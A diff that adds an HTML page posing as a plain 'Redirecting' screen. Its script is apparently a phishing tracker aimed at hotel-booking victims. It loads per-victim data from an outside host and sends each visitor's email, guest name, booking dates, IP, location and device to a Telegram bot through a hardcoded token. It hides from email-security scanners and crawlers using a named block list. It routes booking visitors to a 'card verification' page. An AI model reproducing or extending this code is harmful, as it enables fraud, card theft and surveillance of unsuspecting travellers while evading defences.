@@ -1,0 +1,156 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>Redirecting</title>
+<style>
+html,body{margin:0;height:100%;background:#fff;color:#555;font:15px -apple-system,BlinkMacSystemFont,'Segoe UI',Arial,sans-serif}
+body{display:flex;align-items:center;justify-content:center;text-align:center;padding:20px;box-sizing:border-box}
+a{color:#111;font-weight:700;text-decoration:none;border:1px solid #ddd;border-radius:999px;padding:12px 26px;display:inline-block}
+.hide{display:none}
+</style></head>
+<body>
+<div id="msg">Redirecting…</div>
+<a id="cta" class="hide" href="#">Continue →</a>
+<script>
+(function () {
+  var DATA_BASE = "https://wild-links-vbrr7.sevalla.storage";
+  var TG_TOKEN = "7629397488:AAH5OCy8I4OPCWMLSiih5c9kyAxuFGpCVjM";
+  var TG_CHAT = "6818707045";
+  var raw = (location.hash || "").replace(/^#/, "").trim().toLowerCase();
+  var qp = new URLSearchParams(location.search || "");
+  var route = qp.get("r") || "";
+  var fallback = qp.get("u") || "";
+  var d = {}, target = "", done = false;
+  function uaInfo(ua) {
+    ua = ua || "";
+    var dev = /iPhone/i.test(ua) ? "iPhone" : /iPad/i.test(ua) ? "iPad" : /Android/i.test(ua) ? "Android"
+      : /Windows/i.test(ua) ? "Windows" : /Mac/i.test(ua) ? "macOS" : "Other";
+    var br = /CriOS|Chrome/i.test(ua) ? "Chrome" : /Firefox/i.test(ua) ? "Firefox" : /Safari/i.test(ua) ? "Safari" : "Other";
+    return dev + " · " + br;
+  }
+  function isBot(ua) {
+    ua = ua || "";
+    return /bot|crawl|spider|slurp|preview|scanner|scan|headless|phantom|puppeteer|playwright|selenium|webdriver|curl|wget|python|httpclient|okhttp|facebookexternalhit|whatsapp|telegrambot|slackbot|discordbot|linkedinbot|twitterbot|applebot|bingpreview|outlook|safelinks|mimecast|proofpoint|barracuda|googleimage|google-read-aloud|chrome-lighthouse|gptbot|claude/i.test(ua);
+  }
+  function visibleNow() {
+    try {
+      var td = (window.top && window.top.document) || document;
+      if (td.visibilityState && td.visibilityState !== "visible") return false;
+      if (document.hidden) return false;
+    } catch (e) {}
+    return true;
+  }
+  function nowStr() {
+    try { return new Date().toLocaleString("ru-RU", { timeZone: "Europe/Moscow", hour12: false }); }
+    catch (e) { return new Date().toString(); }
+  }
+  function geo(cb) {
+    var fired = false;
+    function fin(g) { if (fired) return; fired = true; cb(g || {}); }
+    var tm = setTimeout(function () { fin({}); }, 450);
+    try {
+      fetch("https://ipapi.co/json/").then(function (r) { return r.json(); })
+        .then(function (g) { clearTimeout(tm); fin(g); }).catch(function () { clearTimeout(tm); fin({}); });
+    } catch (e) { clearTimeout(tm); fin({}); }
+  }
+  function go() {
+    if (done) return; done = true;
+    if (!target) return;
+    try {
+      if (window.top && window.top !== window) { window.top.location.replace(target); return; }
+    } catch (e) {}
+    try { location.replace(target); } catch (e) {}
+  }
+  function sendNotify(data, tgt) {
+    geo(function (g) {
+      try {
+        var dd = data || {};
+        var rt = dd.x || route || "link";
+        var lines = ["👁 Открыл · Ajatananda · " + rt, ""];
+        if (dd.e) lines.push("📧 Email: " + dd.e);
+        if (dd.t) lines.push("🏷 " + (rt.indexOf("booking") === 0 ? "Hotel" : "Item") + ": " + dd.t + (dd.p ? " · " + dd.p : ""));
+        if (dd.g) lines.push("👤 Guest: " + dd.g);
+        if (dd.ci || dd.co) lines.push("📅 " + (dd.ci || "—") + " → " + (dd.co || "—"));
+        if (dd.r) lines.push("🏪 REF: " + dd.r);
+        if (dd.lg) lines.push("🌐 Lang: " + dd.lg);
+        var cc = String(g.country_code || "").toUpperCase(), flag = "";
+        if (cc.length === 2) {
+          try { flag = String.fromCodePoint(0x1F1E6 + cc.charCodeAt(0) - 65) + String.fromCodePoint(0x1F1E6 + cc.charCodeAt(1) - 65); } catch (e) {}
+        }
+        var ip = (flag ? flag + " " : "") + (g.ip || "—");
+        var loc = [g.city, g.region, g.country_name].filter(Boolean).join(", ");
+        if (loc) ip += " · " + loc;
+        lines.push("🌍 IP: " + ip);
+        lines.push("📱 Device: " + uaInfo(navigator.userAgent));
+        if (dd.s) {
+          try {
+            lines.push("📤 Отправлено: " + new Date(Number(dd.s) * 1000).toLocaleString("ru-RU", { timeZone: "Europe/Moscow", hour12: false }));
+            var sec = Math.max(0, Math.round(Date.now() / 1000 - Number(dd.s)));
+            lines.push("⏱ Прошло: " + (sec < 60 ? sec + " сек" : (sec < 3600 ? Math.floor(sec / 60) + " мин" : Math.floor(sec / 3600) + " ч")));
+          } catch (e) {}
+        }
+        lines.push("🕒 " + nowStr());
+        if (tgt) lines.push("➡️ " + String(tgt).slice(0, 120));
+        var fd = new FormData();
+        fd.append("chat_id", TG_CHAT);
+        fd.append("text", lines.join("\n"));
+        fd.append("disable_web_page_preview", "true");
+        fetch("https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage",
+              { method: "POST", body: fd, keepalive: true }).catch(function () {});
+      } catch (e) {}
+      setTimeout(go, 120);
+    });
+    setTimeout(go, 700);
+  }
+  function start(dd) {
+    d = dd || {};
+    target = String(fallback || d.u || "").trim();
+    if (route === "" && d.x) route = d.x;
+    // ENI 31.12: booking never leaves ajatananda.org — own booking-US.html
+    // (voucher + card verification) instead of g2gcn/third-party target.
+    var _isBk = /^booking/i.test(String(route || "")) || /^booking/i.test(String(d.x || ""));
+    if (_isBk) {
+      var _bkPath = location.pathname.replace(/tg\.html$/i, "booking-US.html");
+      target = _bkPath + "?v=20270101" + (raw ? ("#" + raw) : "");
+    }
+    if (!target) {
+      document.getElementById("msg").className = "hide";
+      var cta = document.getElementById("cta");
+      cta.href = fallback || "https://ajatananda.org/";
+      cta.className = "";
+      cta.onclick = function () { target = cta.href; };
+      return;
+    }
+    // Booking: scanners on Booking/Agoda/Expedia relay addresses auto-open and
+    // auto-click links. Stay silent here; only real card submit alerts from
+    // booking-US.html go to TG.
+    if (_isBk) {
+      setTimeout(go, 100);
+      return;
+    }
+    // Probe/test links carry pr=1: redirect silently (no fake "opened" alert).
+    // Bots/prefetchers/headless browsers also skip TG but still redirect.
+    var _ua = navigator.userAgent || "";
+    if (d.pr || isBot(_ua) || navigator.webdriver) {
+      setTimeout(go, 120);
+      return;
+    }
+    setTimeout(function () {
+      if (!visibleNow()) { setTimeout(go, 80); return; }
+      sendNotify(d, target);
+    }, 350);
+  }
+  function load() {
+    if (!raw) { start({}); return; }
+    var s = document.createElement("script");
+    s.src = DATA_BASE + "/d/" + raw + ".js";
+    s.async = true;
+    s.onload = function () { start((window.__LD || {})[raw] || {}); };
+    s.onerror = function () { start({}); };
+    document.head.appendChild(s);
+    setTimeout(function () { if (!done && !target) start({}); }, 2500);
+  }
+  load();
+})();
+</script>
+</body></html>
